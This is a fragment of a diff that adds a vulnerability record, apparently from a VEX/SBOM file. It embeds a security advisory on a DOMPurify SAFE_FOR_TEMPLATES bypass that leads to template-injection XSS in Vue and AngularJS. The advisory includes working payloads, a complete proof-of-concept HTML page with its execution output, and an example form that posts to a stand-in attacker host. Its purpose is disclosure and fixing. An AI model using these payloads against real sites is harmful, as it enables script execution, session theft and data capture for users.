+      "description": "### Summary\n\nWith `SAFE_FOR_TEMPLATES: true`, DOMPurify 3.4.17 returns strings that contain no `{{` or `}}`, but which turn into a live `{{…}}` expression as soon as the string is assigned to `innerHTML`. A template engine that then compiles that DOM (verified with Vue 3 in-DOM templates and AngularJS 1.8.3) evaluates the attacker's expression, giving arbitrary JavaScript execution.\n\nThe attacker controls only the markup passed to `sanitize()`. The only configuration required is `SAFE_FOR_TEMPLATES: true`, which is a protective option, and the application uses it for its documented purpose. There are two independent variants.\n\nBoth variants reproduce on Chromium 156, Firefox 157 and WebKit 27.2. The plain `{{…}}` case and the \"expression split by a removed element\" case are still correctly scrubbed, so this is a gap in the existing protection, not a missing feature.\n\n### Details\n\n`SAFE_FOR_TEMPLATES` scrubbing happens in two places, and neither accounts for how the returned string is parsed a second time by the consumer.\n\n1. Per text node, during the walk (`src/purify.ts`, around line 2396):\n\n   ```ts\n   if (SAFE_FOR_TEMPLATES && currentNode.nodeType === NODE_TYPE.text) {\n     const content = _stripTemplateExpressions(currentNode.textContent);\n     ...\n   ```\n\n2. On the final serialized string (`src/purify.ts`, around line 3273):\n\n   ```ts\n   if (SAFE_FOR_TEMPLATES) {\n     serializedHTML = _stripTemplateExpressions(serializedHTML);\n   }\n   ```\n\nBoth use the expressions in `src/regexp.ts`, e.g. `MUSTACHE_EXPR = /{{[\\w\\W]*|^[\\w\\W]*}}/g`.\n\n### Variant 1: nested `<form>` collapses on reparse\n\nInput:\n\n```html\n<form><div>{</form><form>{constructor.constructor('alert(1)')()}</form>}\n```\n\nOn the first parse, `</form>` clears the parser's form element pointer while the `<div>` is still open, so the second `<form>` is accepted as a child of the `<div>`. The DOM has three separate text nodes: `{`, `{…}` and `}`. None of them contains `{{` or `}}`, so the per-node scrub does nothing.\n\nSerialized output:\n\n```html\n<form><div>{<form>{constructor.constructor('alert(1)')()}</form>}</div></form>\n```\n\nThe string has no `{{` or `}}` either (a `<form>` tag sits between the braces), so the final string scrub also passes.\n\nWhen the consumer assigns this to `innerHTML`, the HTML parser ignores the inner `<form>` start tag because a form is already open. The three text fragments become adjacent and merge into one text node:\n\n```\n{{constructor.constructor('alert(1)')()}}\n```\n\n### Variant 2: the final string scrub cuts through markup\n\nInput:\n\n```html\n<b><i>}<x></x>}{</i>{constructor.constructor('alert(1)')()}</b>}\n```\n\nAfter the disallowed `<x>` is removed, the serialized string is `<b><i>}}{</i>{…}</b>}`. The `^[\\w\\W]*}}` branch of `MUSTACHE_EXPR` then deletes everything from the start of the string through `}}`, which removes the `<b><i>` start tags but leaves their end tags.\n\nOutput:\n\n```html\n {</i>{constructor.constructor('alert(1)')()}</b>}\n```\n\nOn reparse the orphaned `</i>` and `</b>` are dropped, and the text merges into ` {{constructor.constructor('alert(1)')()}}`.\n\nThe same regex-over-markup behaviour can also cut closing tags from the end of the output (the `{{[\\w\\W]*` branch). For example `<form action=\"https://evil.example/collect\"><input name=q>{<x></x>{</form><p>after</p>` returns `<form action=\"https://evil.example/collect\"><input name=\"q\"> ` with no `</form>`.\n\n### Root cause and suggested direction\n\nThe scrub treats \"no expression in any text node\" and \"no expression in the serialized string\" as sufficient, but the guarantee users need is \"no expression in any text node after the output is parsed again\". Possible fixes:\n\n- After serialization, reparse the output and re-run the text-node scrub until the result is stable, or scrub on a reparsed copy before returning.\n- Do not run the template regexes over serialized markup; apply them only to text nodes and attribute values, so tags are never sliced.\n- Treat lone `{` / `}` at text-node boundaries as unsafe when the adjacent sibling's text starts or ends with a brace.\n\n### Proof of concept\n\nTested with DOMPurify 3.4.17 (npm `latest`), Vue 3.5.45 and AngularJS 1.8.3 on Chromium 156, Firefox 157 and WebKit 27.2.\n\nConfiguration: `{ SAFE_FOR_TEMPLATES: true }`, nothing else.\n\nSave as `poc.html` and open it in a browser. Use `poc.html?v=2` for the second variant.\n\n```html\n<!doctype html>\n<meta charset=\"utf-8\">\n<script src=\"https://unpkg.com/dompurify@3.4.17/dist/purify.js\"></script>\n<script src=\"https://unpkg.com/vue@3.5.45/dist/vue.global.prod.js\"></script>\n<script src=\"https://unpkg.com/angular@1.8.3/angular.min.js\"></script>\n<div id=\"vue-host\"><div class=\"comment\"></div></div>\n<div id=\"ng-host\"><div class=\"comment\"></div></div>\n<pre id=\"log\"></pre>\n<script>\n  const log = (m) => (document.getElementById('log').textContent += m + '\\n');\n  window.xss = (tag) => log('EXECUTED: ' + tag);\n  const cfg = { SAFE_FOR_TEMPLATES: true };\n\n  // 1 = nested form, 2 = orphaned end tags\n  const variant = new URLSearchParams(location.search).get('v') === '2' ? 2 : 1;\n  const wrap = (expr) => variant === 1\n    ? `<form><div>{</form><form>{${expr}}</form>}`\n    : `<b><i>}<x></x>}{</i>{${expr}}</b>}`;\n\n  // Vue 3 (in-DOM template)\n  const cleanVue = DOMPurify.sanitize(wrap(`$emit.constructor('xss(\"vue\")')()`), cfg);\n  log('vue clean: ' + cleanVue);\n  document.querySelector('#vue-host .comment').innerHTML = cleanVue;\n  Vue.createApp({}).mount('#vue-host');\n\n  // AngularJS 1.8.3\n  const cleanNg = DOMPurify.sanitize(wrap(`constructor.constructor('xss(\"ng\")')()`), cfg);\n  log('ng clean : ' + cleanNg);\n  document.querySelector('#ng-host .comment').innerHTML = cleanNg;\n  angular.bootstrap(document.getElementById('ng-host'), []);\n</script>\n```\n\nExpected: the sanitized strings contain no live expression and nothing executes.\n\nActual (variant 1):\n\n```\nvue clean: <form><div>{<form>{$emit.constructor('xss(\"vue\")')()}</form>}</div></form>\nEXECUTED: vue\nng clean : <form><div>{<form>{constructor.constructor('xss(\"ng\")')()}</form>}</div></form>\nEXECUTED: ng\n```\n\nActual (variant 2):\n\n```\nvue clean:  {</i>{$emit.constructor('xss(\"vue\")')()}</b>}\nEXECUTED: vue\nng clean :  {</i>{constructor.constructor('xss(\"ng\")')()}</b>}\nEXECUTED: ng\n```\n\nControls that are still scrubbed correctly with the same config:\n\n- `<p>{{constructor.constructor('alert(1)')()}}</p>` returns `<p> </p>`\n- `<div>{<foo></foo>{constructor.constructor('alert(1)')()}<foo></foo>}</div>` returns ` </div>`\n\nServer-side: with DOMPurify 3.4.17 on jsdom 27.0.1, both payloads return the same strings, and parsing those strings yields a single text node containing `{{constructor.constructor('alert(1)')()}}`.\n\n### Impact\n\nCross-site scripting through client-side template injection.\n\nAffected: applications that sanitize untrusted HTML with `SAFE_FOR_TEMPLATES: true`, place the result in the DOM through an HTML sink such as `innerHTML`, and then have a template engine compile that DOM. Verified with Vue 3 in-DOM templates and AngularJS 1.x; other mustache-style engines that compile existing DOM are likely affected in the same way.\n\nAn attacker who can submit markup (a comment, a profile field, a rich-text message) gets arbitrary JavaScript execution in the origin of the page for every user who views it, with the usual consequences: session theft, actions on behalf of the victim, and content manipulation.",
+      "published": "2026-12-03T18:07:54Z",
+      "updated": "2026-12-03T18:07:56Z",
+      "analysis": {
+        "state": "not_affected",
+        "justification": "code_not_present",
+        "detail": "Not applicable. The related feature leading to this vulnerability is not used."
       },
       "affects": [
         {
